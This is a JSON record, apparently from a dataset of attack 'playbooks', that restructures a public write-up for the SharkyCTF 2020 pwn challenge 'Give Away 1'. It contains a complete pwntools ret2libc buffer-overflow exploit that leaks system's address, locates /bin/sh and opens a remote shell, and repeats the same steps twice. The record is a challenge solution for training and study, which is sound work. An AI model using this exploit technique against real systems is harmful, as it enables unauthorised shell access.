@@ -1,0 +1,264 @@
+{
+  "id": "apoirrier-ctfs-writeups-give-away-1-53c0f64",
+  "technique_id": "TECH-B5B45711EA14E112",
+  "name": "Give Away 1",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "SharkyCTF 2020",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "For this one we are given both a library and the executable. Let's dissasemble the executable with Ghidra. By executing the program, we see that FUN_000104c0 is printf and FUN_000104c8 is fgets called with stdin. So once again, this is a buffer overflow. We'll want to spawn a shell, and a good way to do this is to call system with /bin/sh as argument. This kind of exploit is a ret2lib exploit.",
+  "concept": "Reproduce the documented solution for Give Away 1 and recover the flag.",
+  "objective": "Reproduce the documented solution for Give Away 1 and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Go to system",
+    "Go to system (command 2)",
+    "Find where the argument goes",
+    "Find address of /bin/sh"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "apoirrier/CTFs-writeups",
+    "url": "https://github.com/apoirrier/CTFs-writeups/blob/ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc/SharkyCTF2020/Pwn/GiveAway1.md",
+    "author": "apoirrier",
+    "license": "not stated",
+    "path": "SharkyCTF2020/Pwn/GiveAway1.md",
+    "commit": "ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc",
+    "retrieved_at": "2026-11-23T21:43:57.441137+00:00",
+    "content_sha256": "6548e42984a25764ba2c196f0a062f4a626a311afaffc95f7d889617ec19d385",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "298a9801ac1e884b73968a70d575899b9df906fe301d47de2239c977b967c4b7",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 4,
+      "passed": 4,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "2",
+    "source_urls": [
+      "https://github.com/apoirrier/CTFs-writeups/blob/ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc/SharkyCTF2020/Pwn/GiveAway1.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/apoirrier/CTFs-writeups/blob/ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc/SharkyCTF2020/Pwn/GiveAway1.md"
+  ],
+  "source_repository": "apoirrier/CTFs-writeups",
+  "author": "apoirrier",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 4/4 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-23T21:43:57.441178+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 4/4 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "Give Away 1",
+      "buffer_overflow",
+      "SharkyCTF 2020"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "go-to-system",
+      "phase": "analysis",
+      "title": "Go to system",
+      "action": "First we need to extract the given system address. Then locally I find the offset with gdb. This is the same technique as the one used in GiveAway0, so I won't put it here again. Using gdb I check that I do reach system.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "sh = remote(\"sharkyctf.xyz\", 20334)\n\nprint(sh.recvuntil(\"Give away: \"))\nsystem_string = sh.recvline().decode()\nprint(system_string)\nsystem = int(system_string, 16)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Find where the argument goes",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "go-to-system-command-2",
+      "phase": "analysis",
+      "title": "Go to system (command 2)",
+      "action": "First we need to extract the given system address. Then locally I find the offset with gdb. This is the same technique as the one used in GiveAway0, so I won't put it here again. Using gdb I check that I do reach system.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "OFFSET = 36",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Find where the argument goes",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "find-where-the-argument-goes",
+      "phase": "analysis",
+      "title": "Find where the argument goes",
+      "action": "With gdb, I disassemble system in the library. The argument seems to be fetched at 0x10(%esp): it is passed on the stack. Therefore my payload will be: But doing this will not work, as the stack needs to be 16-bytes aligned, so I need to add dummy 4 bytes before the argument.\n\nDocumented artifact:\n0x0003d200 :     sub    $0xc,%esp\n0x0003d203 :     mov    0x10(%esp),%eax\n0x0003d207 :     call   0x13737d\n0x0003d20c :    add    $0x19adf4,%edx\n0x0003d212 :    test   %eax,%eax\n0x0003d214 :    je     0x3d220 \n0x0003d216 :    add    $0xc,%esp\n0x0003d219 :    jmp    0x3cce0\n0x0003d21e :    xchg   %ax,%ax\n0x0003d220 :    lea    -0x59f29(%edx),%eax\n0x0003d226 :    call   0x3cce0\n0x0003d22b :    test   %eax,%eax\n0x0003d22d :    sete   %al\n0x0003d230 :    add    $0xc,%esp\n0x0003d233 :    movzbl %al,%eax\n0x0003d236 :    ret",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "assembly",
+      "tool": "",
+      "expected": "fill_buffer + addr_system + addr_bin_sh",
+      "next_step": "Find address of /bin/sh",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "find-address-of-bin-sh",
+      "phase": "analysis",
+      "title": "Find address of /bin/sh",
+      "action": "I find a copy of the /bin/sh string using: This gives me the address 0x17e0cf for the string. With gdb, I find 0x3d200 for system.",
+      "purpose": "",
+      "precondition": "",
+      "command": "strings -a -t x libc.so.6 | grep /bin/sh",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "We can finally build the exploit. Flag:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "sh = remote(\"sharkyctf.xyz\", 20334)\n\nprint(sh.recvuntil(\"Give away: \"))\nsystem_string = sh.recvline().decode()\nprint(system_string)\nsystem = int(system_string, 16)\n\nOFFSET = 36\nbin_sh = system + 0x17e0cf - 0x3d200\n\npayload = b'A'*OFFSET + p32(system) + p32(0) + p32(bin_sh)\nprint(payload)\nsh.sendline(payload)\nsh.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "go-to-system",
+      "phase": "analysis",
+      "title": "Go to system",
+      "action": "First we need to extract the given system address. Then locally I find the offset with gdb. This is the same technique as the one used in GiveAway0, so I won't put it here again. Using gdb I check that I do reach system.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "sh = remote(\"sharkyctf.xyz\", 20334)\n\nprint(sh.recvuntil(\"Give away: \"))\nsystem_string = sh.recvline().decode()\nprint(system_string)\nsystem = int(system_string, 16)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Find where the argument goes",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "go-to-system-command-2",
+      "phase": "analysis",
+      "title": "Go to system (command 2)",
+      "action": "First we need to extract the given system address. Then locally I find the offset with gdb. This is the same technique as the one used in GiveAway0, so I won't put it here again. Using gdb I check that I do reach system.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "OFFSET = 36",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Find where the argument goes",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "find-where-the-argument-goes",
+      "phase": "analysis",
+      "title": "Find where the argument goes",
+      "action": "With gdb, I disassemble system in the library. The argument seems to be fetched at 0x10(%esp): it is passed on the stack. Therefore my payload will be: But doing this will not work, as the stack needs to be 16-bytes aligned, so I need to add dummy 4 bytes before the argument.\n\nDocumented artifact:\n0x0003d200 :     sub    $0xc,%esp\n0x0003d203 :     mov    0x10(%esp),%eax\n0x0003d207 :     call   0x13737d\n0x0003d20c :    add    $0x19adf4,%edx\n0x0003d212 :    test   %eax,%eax\n0x0003d214 :    je     0x3d220 \n0x0003d216 :    add    $0xc,%esp\n0x0003d219 :    jmp    0x3cce0\n0x0003d21e :    xchg   %ax,%ax\n0x0003d220 :    lea    -0x59f29(%edx),%eax\n0x0003d226 :    call   0x3cce0\n0x0003d22b :    test   %eax,%eax\n0x0003d22d :    sete   %al\n0x0003d230 :    add    $0xc,%esp\n0x0003d233 :    movzbl %al,%eax\n0x0003d236 :    ret",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "assembly",
+      "tool": "",
+      "expected": "fill_buffer + addr_system + addr_bin_sh",
+      "next_step": "Find address of /bin/sh",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "find-address-of-bin-sh",
+      "phase": "analysis",
+      "title": "Find address of /bin/sh",
+      "action": "I find a copy of the /bin/sh string using: This gives me the address 0x17e0cf for the string. With gdb, I find 0x3d200 for system.",
+      "purpose": "",
+      "precondition": "",
+      "command": "strings -a -t x libc.so.6 | grep /bin/sh",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "We can finally build the exploit. Flag:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "sh = remote(\"sharkyctf.xyz\", 20334)\n\nprint(sh.recvuntil(\"Give away: \"))\nsystem_string = sh.recvline().decode()\nprint(system_string)\nsystem = int(system_string, 16)\n\nOFFSET = 36\nbin_sh = system + 0x17e0cf - 0x3d200\n\npayload = b'A'*OFFSET + p32(system) + p32(0) + p32(bin_sh)\nprint(payload)\nsh.sendline(payload)\nsh.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "netcat",
+    "python",
+    "pwntools",
+    "gdb",
+    "strings",
+    "ghidra"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-23T21:43:57.449753+00:00",
+  "updated_at": "2026-11-26T14:18:05.164690+00:00"
+}
